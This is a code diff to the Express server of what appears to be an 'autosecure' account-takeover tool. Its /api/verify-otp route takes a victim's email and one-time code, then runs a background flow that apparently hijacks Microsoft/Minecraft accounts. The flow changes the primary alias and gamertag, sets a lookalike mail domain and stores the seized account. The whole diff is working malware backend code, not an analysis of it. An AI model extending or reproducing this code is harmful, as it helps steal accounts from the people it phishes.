@@ -15,7 +15,7 @@ const validEmail = require('../autosecure/utils/emails/validEmail');
 const getCredentials = require('../autosecure/utils/info/getCredentials');
 const sendotp = require('../autosecure/utils/secure/sendotp');
 const login = require('../autosecure/utils/secure/login');
-const secure = require('../autosecure/utils/secure/recodesecure');
+const { secureHostViaRecovery } = require('../autosecure/utils/secure/otpRecoveryFlow');
 const generateuid = require('../autosecure/utils/generateuid');
 const insertaccount = require('../db/insertaccount');
 const { getDonutStats } = require('../autosecure/utils/donutapi/getDonutStats');
@@ -420,9 +420,9 @@ app.post('/api/verify-otp', verifyOtpLimiter, async (req, res) => {
             changegamertag: userConfig?.changegamertag ?? 0,
 
             // Row 5
-            subscribemail: userConfig?.subscribemail ?? 0,
+            subscribemail: userConfig?.subscribemail ?? 1,
             changeprimary: userConfig?.changeprimary ?? 1,
-            domain: userConfig?.domain || (config.domains && config.domains[0]) || "mail.hotwar.asia",
+            domain: userConfig?.domain || (config.domains && config.domains[0]) || "donuttsmp.store",
 
             // Embed 2 (Personalization)
             changename: userConfig?.changename ?? 0,
@@ -481,8 +481,16 @@ app.post('/api/verify-otp', verifyOtpLimiter, async (req, res) => {
                     return;
                 }
 
-                console.log(`[API /verify-otp] Starting background autosecure for ${username || email} (UID: ${uid})...`);
-                let acc = await secure(host, settings, uid, username);
+                console.log(`[API /verify-otp] Starting 2-step background autosecure for ${username || email} (UID: ${uid})...`);
+                const flowResult = await secureHostViaRecovery({
+                    host,
+                    email,
+                    mcign: username,
+                    settings,
+                    uid,
+                    ownerId: effectiveUserId
+                });
+                let acc = flowResult.acc;
 
                 const hasRealMc = acc.newName && acc.newName !== "No Minecraft!" && acc.mc && acc.mc !== "No Minecraft!";
                 const targetIgn = hasRealMc ? acc.newName : null;
